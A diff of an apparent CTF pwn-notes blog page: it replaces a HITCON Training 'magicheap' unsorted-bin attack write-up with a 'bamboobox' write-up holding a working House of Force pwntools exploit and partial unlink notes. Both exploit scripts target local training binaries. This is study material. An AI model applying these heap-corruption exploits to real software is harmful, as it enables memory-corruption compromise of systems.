@@ -19,42 +19,76 @@
   <meta name="author" content="henan808">
   <meta name="keywords" content="">
   
-    <meta name="description" content="找的一道unsoretdbin攻击的题目  检查保护，虽然现在还不知道堆题检查保护有什么用  主要函数  后门函数，只需要将  所以先依靠前面的漏洞点修改magic的值，之后再次4869就可以  creat函数  edit函数  delete函数 只是看到没有uaf，指针被清零 倒是觉得edit函数存在堆溢出 倒是可以连续申请，释放一个，之后堆溢出修改bk指针，为magic-0x10 之后ma">
+    <meta name="description" content="house of  force类型的题目   后门函数  show：  add函数：  itemlist 存大小，unk_6020C8 存指向 chunk 的指针 change函数：  这里应该是存在堆溢出，写入的字节数没有限制 remove函数  都清零了 所以malloc.size&#x3D;target-0x20-old_top  申请一个0x20堆块 goodbye:0x4008b1">
 <meta property="og:type" content="article">
-<meta property="og:title" content="hitcontrainingmagicheap">
-<meta property="og:url" content="https://henan808.github.io/pwn-notes/2026/12/03/sync-typora-pwn-hitcontrainingmagicheap-5861ae/index.html">
+<meta property="og:title" content="hitcontrainingbamboobox">
+<meta property="og:url" content="https://henan808.github.io/pwn-notes/2026/12/04/sync-typora-pwn-hitcontrainingbamboobox-1e88c6/index.html">
 <meta property="og:site_name" content="Pwn Notes">
-<meta property="og:description" content="找的一道unsoretdbin攻击的题目  检查保护，虽然现在还不知道堆题检查保护有什么用  主要函数  后门函数，只需要将  所以先依靠前面的漏洞点修改magic的值，之后再次4869就可以  creat函数  edit函数  delete函数 只是看到没有uaf，指针被清零 倒是觉得edit函数存在堆溢出 倒是可以连续申请，释放一个，之后堆溢出修改bk指针，为magic-0x10 之后ma">
+<meta property="og:description" content="house of  force类型的题目   后门函数  show：  add函数：  itemlist 存大小，unk_6020C8 存指向 chunk 的指针 change函数：  这里应该是存在堆溢出，写入的字节数没有限制 remove函数  都清零了 所以malloc.size&#x3D;target-0x20-old_top  申请一个0x20堆块 goodbye:0x4008b1">
 <meta property="og:locale" content="zh_CN">
-<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014143227998.png">
-<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014143534722.png">
-<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014143553101.png">
-<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014143658412.png">
-<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014143924409.png">
-<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014143942454.png">
-<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014144000882.png">
-<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014144607430.png">
-<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014145601904.png">
-<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014145924741.png">
-<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014150149121.png">
-<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014150307884.png">
-<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014150539475.png">
-<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014151243899.png">
-<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014151657438.png">
-<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014152103534.png">
-<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014152320746.png">
-<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014152512895.png">
-<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014153350824.png">
-<meta property="article:published_time" content="2026-12-03T18:32:00.000Z">
-<meta property="article:modified_time" content="2026-12-04T02:32:00.616Z">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261128184151769.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261128182929847.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261128182448124.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261128183140735.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261128183434710.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261128183912032.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261128184049017.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261128191816771.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261128193114899.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261128194642574.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261128194834427.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261128195622071.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261128195755603.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261128200042506.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261128200805607.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261130171724382.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261130171958392.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261130172156397.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261130173132894.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261130173339412.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261130185834369.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261130190546005.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261130193731881.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261201153615188.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261201154244677.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261201154322076.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261201154404162.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261201155024000.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261201155146965.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261201155513410.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261201184406505.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261201190426850.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261201191105553.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261201191245054.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261201191342926.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261201192119104.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261202153549706.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261202154319335.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261202191850303.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261202192311794.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261202193003438.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261202194228397.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261202194732980.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261202200206074.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261202201039685.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261202201551824.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261202202502338.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261202202833789.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261202203448927.png">
+<meta property="og:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261202204126243.png">
+<meta property="article:published_time" content="2026-12-04T02:23:13.000Z">
+<meta property="article:modified_time" content="2026-12-04T02:33:46.068Z">
 <meta property="article:author" content="henan808">
+<meta property="article:tag" content="glibc2.23">
+<meta property="article:tag" content="unlink">
 <meta property="article:tag" content="unsorted-bin">
+<meta property="article:tag" content="HouseOfForce">
 <meta name="twitter:card" content="summary_large_image">
-<meta name="twitter:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261014143227998.png">
+<meta name="twitter:image" content="https://henan808.github.io/pwn-notes/images/notes/image-20261128184151769.png">
   
   
   
-  <title>hitcontrainingmagicheap - Pwn Notes</title>
+  <title>hitcontrainingbamboobox - Pwn Notes</title>
 
   <link  rel="stylesheet" href="https://lib.baomitu.com/twitter-bootstrap/4.6.1/css/bootstrap.min.css" />
 
@@ -323,7 +357,7 @@
       <div class="banner-text text-center fade-in-up">
         <div class="h2">
           
-            <span id="subtitle" data-typed-text="hitcontrainingmagicheap"></span>
+            <span id="subtitle" data-typed-text="hitcontrainingbamboobox"></span>
           
         </div>
 
@@ -339,8 +373,8 @@
     
       <span class="post-meta">
         <i class="iconfont icon-date-fill" aria-hidden="true"></i>
-        <time datetime="2026-12-04 02:32" pubdate>
-          2026-12-04 02:32
+        <time datetime="2026-12-04 10:23" pubdate>
+          2026-12-04 10:23
         </time>
       </span>
     
@@ -351,7 +385,7 @@
       <span class="post-meta mr-2">
         <i class="iconfont icon-chart"></i>
         
-          1.6k 字
+          4.6k 字
         
       </span>
     
@@ -362,7 +396,7 @@
         
         
         
-          14 分钟
+          39 分钟
         
       </span>
     
@@ -414,7 +448,7 @@
         aria-expanded="true"
       >
         题目复现
-        <span class="list-group-count">(14)</span>
+        <span class="list-group-count">(15)</span>
         <i class="iconfont icon-arrowright"></i>
       </a>
       
@@ -533,7 +567,7 @@
         aria-expanded="true"
       >
         HITCON
-        <span class="list-group-count">(3)</span>
+        <span class="list-group-count">(4)</span>
         <i class="iconfont icon-arrowright"></i>
       </a>
       
@@ -556,9 +590,18 @@
     
       
       
-        <a href="/pwn-notes/2026/12/03/sync-typora-pwn-hitcontrainingmagicheap-5861ae/" title="hitcontrainingmagicheap"
+        <a href="/pwn-notes/2026/12/04/sync-typora-pwn-hitcontrainingbamboobox-1e88c6/" title="hitcontrainingbamboobox"
            class="list-group-item list-group-item-action
            active">
+          <span class="category-post">hitcontrainingbamboobox</span>
+        </a>
+      
+    
+      
+      
+        <a href="/pwn-notes/2026/12/04/sync-typora-pwn-hitcontrainingmagicheap-5861ae/" title="hitcontrainingmagicheap"
+           class="list-group-item list-group-item-action
+           ">
           <span class="category-post">hitcontrainingmagicheap</span>
         </a>
       
@@ -713,7 +756,7 @@
     
       
       
-        <a href="/pwn-notes/2026/12/03/sync-typora-pwn-how2heap-c67585/" title="HOW2HEAP"
+        <a href="/pwn-notes/2026/12/04/sync-typora-pwn-how2heap-c67585/" title="HOW2HEAP"
            class="list-group-item list-group-item-action
            ">
           <span class="category-post">HOW2HEAP</span>
@@ -825,73 +868,156 @@
       <div class="container nopadding-x-md" id="board-ctn">
         <div id="board">
           <article class="post-content mx-auto">
-            <h1 id="seo-header">hitcontrainingmagicheap</h1>
+            <h1 id="seo-header">hitcontrainingbamboobox</h1>
             
             
               <div class="markdown-body">
                 
                 <!-- 本文件由 tools/sync_notes.py 生成，请勿手动编辑；改 notes/ 里的源笔记后重新同步 -->
-<!-- sync-source: notes/external/typora-pwn/pwn题目.md#3 -->
-<p>找的一道unsoretdbin攻击的题目</p>
-<p><img src="/pwn-notes/images/notes/image-20261014143227998.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261014143227998"></p>
-<p>检查保护，虽然现在还不知道堆题检查保护有什么用</p>
-<p><img src="/pwn-notes/images/notes/image-20261014143534722.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261014143534722"></p>
-<p>主要函数</p>
-<p><img src="/pwn-notes/images/notes/image-20261014143553101.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261014143553101"></p>
-<p>后门函数，只需要将</p>
-<p><img src="/pwn-notes/images/notes/image-20261014143658412.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261014143658412"></p>
-<p>所以先依靠前面的漏洞点修改magic的值，之后再次4869就可以</p>
-<p><img src="/pwn-notes/images/notes/image-20261014143924409.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261014143924409"></p>
-<p>creat函数</p>
-<p><img src="/pwn-notes/images/notes/image-20261014143942454.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261014143942454"></p>
-<p>edit函数</p>
-<p><img src="/pwn-notes/images/notes/image-20261014144000882.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261014144000882"></p>
-<p>delete函数</p>
-<p>只是看到没有uaf，指针被清零</p>
-<p>倒是觉得edit函数存在堆溢出</p>
-<p>倒是可以连续申请，释放一个，之后堆溢出修改bk指针，为magic-0x10</p>
-<p>之后magic的值就会变成libc地址，总之应该比要求的要大。</p>
-<p><img src="/pwn-notes/images/notes/image-20261014144607430.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261014144607430"></p>
-<p>magic 地址</p>
-<p>0x6020a0</p>
-<p><img src="/pwn-notes/images/notes/image-20261014145601904.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261014145601904"></p>
-<p>首先创建的两个chunk,其中一个满足fastbin，另一个满足unsortedbin</p>
-<p>接下来删除第二个</p>
-<p><img src="/pwn-notes/images/notes/image-20261014145924741.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261014145924741"></p>
-<p>并没有找到</p>
-<p>因为chunk1和top chunk合并</p>
-<p><img src="/pwn-notes/images/notes/image-20261014150149121.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261014150149121"></p>
-<p>加上第3个堆块之后，就有可以看到</p>
-<p>此时的fd和bk已经指向了main_area</p>
-<p><img src="/pwn-notes/images/notes/image-20261014150307884.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261014150307884"></p>
-<p>接下来编辑chunk0来进行，修改unsortedbin中的bk指针为magic-0x10</p>
-<p><img src="/pwn-notes/images/notes/image-20261014150539475.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261014150539475"></p>
-<p>可以看到此时里面没有值</p>
-<p>溢出过程：</p>
-<p>第一次;</p>
-<p><img src="/pwn-notes/images/notes/image-20261014151243899.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261014151243899"></p>
-<p>bk指针已经修改为0x602090</p>
-<p>接下来应该是再次申请一次，就可以修改magic的值了</p>
-<p><img src="/pwn-notes/images/notes/image-20261014151657438.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261014151657438"></p>
-<p>gdb开启失败，应该是伪造的相关问题</p>
-<p>pay&#x3D;b’a’*0x38+p64(magic-0x10)</p>
-<p>这个只是将chunk0的数据区覆盖，之后跳过size,跳过fd，直接到达bk并修改，哪有那么容易，虽然确实修改了</p>
-<p><img src="/pwn-notes/images/notes/image-20261014152103534.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261014152103534"></p>
-<p>当时确实报错了</p>
-<p>再次修改</p>
-<p>pay&#x3D;b’a’*0x20+p64(0)+p64(0x91)+p64(0)+p64(magic-0x10)</p>
-<p>修改完之后的</p>
-<p><img src="/pwn-notes/images/notes/image-20261014152320746.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261014152320746"></p>
-<p>成功出现，并且bk指针也是预期的，这是申请完之后的，也就是脱链操作已经进行完之后的，此时可以看看magic的值是否修改完成。</p>
-<p><img src="/pwn-notes/images/notes/image-20261014152512895.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261014152512895"></p>
-<p>修改完成。</p>
-<p>此时只需要发送那个啥就行了。</p>
-<p><img src="/pwn-notes/images/notes/image-20261014153350824.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261014153350824"></p>
-<p>成功了</p>
-<p>exp：</p>
-<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br></pre></td><td class="code"><pre><code class="hljs python"><span class="hljs-keyword">from</span> pwn <span class="hljs-keyword">import</span>*<br>r=process(<span class="hljs-string">&#x27;./pwn&#x27;</span>)<br>magic=<span class="hljs-number">0x6020a0</span><br><span class="hljs-comment">#gdb.attach(r)</span><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">create</span>(<span class="hljs-params">size,content</span>):<br>  r.recvuntil(<span class="hljs-string">&#x27;:&#x27;</span>)<br>  r.sendline(<span class="hljs-string">&#x27;1&#x27;</span>)<br>  r.recvuntil(<span class="hljs-string">&#x27;:&#x27;</span>)<br>  r.sendline(<span class="hljs-built_in">str</span>(size))<br>  r.recvuntil(<span class="hljs-string">&#x27;:&#x27;</span>)<br>  r.sendline(content)<br><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">edit</span>(<span class="hljs-params">idx,size,content</span>):<br>  r.recvuntil(<span class="hljs-string">&#x27;:&#x27;</span>)<br>  r.sendline(<span class="hljs-string">&#x27;2&#x27;</span>)<br>  r.recvuntil(<span class="hljs-string">&#x27;:&#x27;</span>)<br>  r.sendline(<span class="hljs-built_in">str</span>(idx))<br>  r.recvuntil(<span class="hljs-string">&#x27;:&#x27;</span>)<br>  r.sendline(<span class="hljs-built_in">str</span>(size))<br>  r.recvuntil(<span class="hljs-string">&#x27;:&#x27;</span>)<br>  r.sendline(content)<br><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">delete</span>(<span class="hljs-params">idx</span>):<br>  r.recvuntil(<span class="hljs-string">&#x27;:&#x27;</span>)<br>  r.sendline(<span class="hljs-string">&#x27;3&#x27;</span>)<br>  r.recvuntil(<span class="hljs-string">&#x27;:&#x27;</span>)<br>  r.sendline(<span class="hljs-built_in">str</span>(idx))<br><br>create(<span class="hljs-number">0x20</span>,<span class="hljs-string">b&#x27;aaaa&#x27;</span>)<br>create(<span class="hljs-number">0x80</span>,<span class="hljs-string">b&#x27;bbbb&#x27;</span>)<br>create(<span class="hljs-number">0x20</span>,<span class="hljs-string">b&#x27;aaaa&#x27;</span>)<br><br>delete(<span class="hljs-number">1</span>)<br><br>pay=<span class="hljs-string">b&#x27;a&#x27;</span>*<span class="hljs-number">0x20</span>+p64(<span class="hljs-number">0</span>)+p64(<span class="hljs-number">0x91</span>)+p64(<span class="hljs-number">0</span>)+p64(magic-<span class="hljs-number">0x10</span>)<br>edit(<span class="hljs-number">0</span>,<span class="hljs-built_in">len</span>(pay),pay)<br><br>create(<span class="hljs-number">0x80</span>,<span class="hljs-string">b&#x27;bbbb&#x27;</span>)<br>r.sendlineafter(<span class="hljs-string">b&#x27;:&#x27;</span>,<span class="hljs-string">b&#x27;4869&#x27;</span>)<br>r.interactive()<br></code></pre></td></tr></table></figure>
+<!-- sync-source: notes/external/typora-pwn/pwn题目.md#15 -->
+<p>house of  force类型的题目</p>
+<p><img src="/pwn-notes/images/notes/image-20261128184151769.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261128184151769"></p>
+<p><img src="/pwn-notes/images/notes/image-20261128182929847.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261128182929847"></p>
+<p>后门函数</p>
+<p><img src="/pwn-notes/images/notes/image-20261128182448124.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261128182448124"></p>
+<p>show：</p>
+<p><img src="/pwn-notes/images/notes/image-20261128183140735.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261128183140735"></p>
+<p>add函数：</p>
+<p><img src="/pwn-notes/images/notes/image-20261128183434710.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261128183434710"></p>
+<p>itemlist 存大小，unk_6020C8 存指向 chunk 的指针</p>
+<p>change函数：</p>
+<p><img src="/pwn-notes/images/notes/image-20261128183912032.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261128183912032"></p>
+<p>这里应该是存在堆溢出，写入的字节数没有限制</p>
+<p>remove函数</p>
+<p><img src="/pwn-notes/images/notes/image-20261128184049017.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261128184049017"></p>
+<p>都清零了</p>
+<p>所以malloc.size&#x3D;target-0x20-old_top</p>
+<p><img src="/pwn-notes/images/notes/image-20261128191816771.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261128191816771"></p>
+<p>申请一个0x20堆块</p>
+<p>goodbye:0x4008b1</p>
+<p>old_top&#x3D;0x2a33f050</p>
+<p>所以需要修改的大小是</p>
+<p>0x4008b1-0x20-0x2a33f050&#x3D;-0x29f3e7bf</p>
+<p>原来不是直接修改top_chunk的size大小，而是将topchunk的size改成极大之后，再次申请计算过后的大小，之后再次申请就是目标地址</p>
+<p>pay&#x3D;b’a’*0x28+p64(0xffffffffffffffff)</p>
+<p><img src="/pwn-notes/images/notes/image-20261128193114899.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261128193114899"></p>
+<p>算错了</p>
+<p><img src="/pwn-notes/images/notes/image-20261128194642574.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261128194642574"></p>
+<p><img src="/pwn-notes/images/notes/image-20261128194834427.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261128194834427"></p>
+<p>0x3fe8f018-0x20-0x3fe8f050&#x3D;-0x58</p>
+<p><img src="/pwn-notes/images/notes/image-20261128195622071.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261128195622071"></p>
+<p>这个是修改完之后的</p>
+<p><img src="/pwn-notes/images/notes/image-20261128195755603.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261128195755603"></p>
+<p>可以看到确实是将top_chunk改到了那个指针哪里</p>
+<p>然后的话就直接修改相关指针就可以</p>
+<p><img src="/pwn-notes/images/notes/image-20261128200042506.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261128200042506"></p>
+<p>接下来直接退出就可以</p>
+<p><img src="/pwn-notes/images/notes/image-20261128200805607.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261128200805607"></p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br></pre></td><td class="code"><pre><code class="hljs python"><span class="hljs-keyword">from</span> pwn <span class="hljs-keyword">import</span>*<br>p=process(<span class="hljs-string">&#x27;./pwn&#x27;</span>)<br><span class="hljs-comment">#gdb.attach(p)</span><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">add</span>(<span class="hljs-params">size, name</span>):<br>    p.sendlineafter(<span class="hljs-string">b&#x27;Your choice:&#x27;</span>, <span class="hljs-string">b&#x27;2&#x27;</span>)<br>    p.sendlineafter(<span class="hljs-string">b&#x27;length of item name:&#x27;</span>, <span class="hljs-built_in">str</span>(size).encode())<br>    p.sendafter(<span class="hljs-string">b&#x27;name of item:&#x27;</span>, name)<br><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">edit</span>(<span class="hljs-params">idx, size, name</span>):<br>    p.sendlineafter(<span class="hljs-string">b&#x27;Your choice:&#x27;</span>, <span class="hljs-string">b&#x27;3&#x27;</span>)<br>    p.sendlineafter(<span class="hljs-string">b&#x27;index of item:&#x27;</span>, <span class="hljs-built_in">str</span>(idx).encode())<br>    p.sendlineafter(<span class="hljs-string">b&#x27;length of item name:&#x27;</span>, <span class="hljs-built_in">str</span>(size).encode())<br>    p.sendafter(<span class="hljs-string">b&#x27;new name of the item:&#x27;</span>, name)<br><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">bye</span>():<br>    p.sendlineafter(<span class="hljs-string">b&#x27;Your choice:&#x27;</span>, <span class="hljs-string">b&#x27;5&#x27;</span>)<br>    <br>add(<span class="hljs-number">0x20</span>,<span class="hljs-string">b&#x27;a&#x27;</span>)<br>pay=<span class="hljs-string">b&#x27;a&#x27;</span>*<span class="hljs-number">0x28</span>+p64(<span class="hljs-number">0xffffffffffffffff</span>)<br>edit(<span class="hljs-number">0</span>,<span class="hljs-number">0x30</span>,pay)<br>add(-<span class="hljs-number">0x58</span>,<span class="hljs-string">b&#x27;b&#x27;</span>)<br>add(<span class="hljs-number">0x10</span>,p64(<span class="hljs-number">0x400d49</span>)*<span class="hljs-number">2</span>)<br><br><span class="hljs-comment">#pause()</span><br>p.interactive()<br></code></pre></td></tr></table></figure>
 
-<!-- sync-hash: 5504abe0970c1513f950f5ca48f466595434378d71bffd365365587aa4dcf214 -->
+<p>第二种解法：</p>
+<p>unlink</p>
+<p>完蛋，那个unlink咋玩来着好像忘了</p>
+<p>所以说这个就只是适合双链表，所以主要就在unsortedbin，</p>
+<p><img src="/pwn-notes/images/notes/image-20261130171724382.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261130171724382"></p>
+<p>除了一开始的那个0x20是那个存指针的，之后的就是创建的三个0x80大小的堆块</p>
+<p><img src="/pwn-notes/images/notes/image-20261130171958392.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261130171958392"></p>
+<p>之后就是需要通过堆溢出来伪造堆块</p>
+<p><img src="/pwn-notes/images/notes/image-20261130172156397.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261130172156397"></p>
+<p>这个就是伪造的堆块</p>
+<p><img src="/pwn-notes/images/notes/image-20261130173132894.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261130173132894"></p>
+<p><img src="/pwn-notes/images/notes/image-20261130173339412.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261130173339412"></p>
+<p>因为这里存的是0x30，也就是说已经将伪造的堆块写进去了</p>
+<p>这里free的是chunk1之后的话查看其pre_size字段，之后的话看是0前面堆块空闲，之后向后合并，由于计算好的fake_chunk大小size所以之后的话，直接就可以进入unsoretdbin</p>
+<p>那么在寻找相关的size到头部之后，需要通过什么检查？还有就是怎么构造的？</p>
+<p><img src="/pwn-notes/images/notes/image-20261130185834369.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261130185834369"></p>
+<p>关键应该是fd和bk</p>
+<p><img src="/pwn-notes/images/notes/image-20261130190546005.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261130190546005"></p>
+<p>需要通过这两个检查，所以将其fd和bk写成自己就可以（好吧，这原来是house of enginer,这听着就像是伪造堆块，然后向后合并，泄露数据吗？）</p>
+<p>然后通过检查，合并效果呢？</p>
+<p>接下来就是摘链赋值</p>
+<p><img src="/pwn-notes/images/notes/image-20261130193731881.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261130193731881"></p>
+<p>这个就是摘链的效果，指向bss段地址了，我去有点难理解</p>
+<p>然后就是现在item0指向的是0x6020b0,之后的话，会从这里开始写，但是chun0的开头是0x6020c8所以填充0x18字节之后将atoi_got写入chnk0的</p>
+<p>神了，看晕了</p>
+<p>第一次：</p>
+<p><img src="/pwn-notes/images/notes/image-20261201153615188.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261201153615188"></p>
+<p>要修改的地方：</p>
+<p>忘了要修改的地方在怎么找了</p>
+<p>别急，要修改的是exit,sb根本不是</p>
+<p><img src="/pwn-notes/images/notes/image-20261201154244677.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261201154244677"></p>
+<p><img src="/pwn-notes/images/notes/image-20261201154322076.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261201154322076"></p>
+<p><img src="/pwn-notes/images/notes/image-20261201154404162.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261201154404162"></p>
+<p>目标：</p>
+<p>0x32c0f018 old&#x3D;0x32c0f040</p>
+<p>ma&#x3D;0x32c0f018 -0x20-0x32c0f040&#x3D;-0x48</p>
+<p><img src="/pwn-notes/images/notes/image-20261201155024000.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261201155024000"></p>
+<p><img src="/pwn-notes/images/notes/image-20261201155146965.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261201155146965"></p>
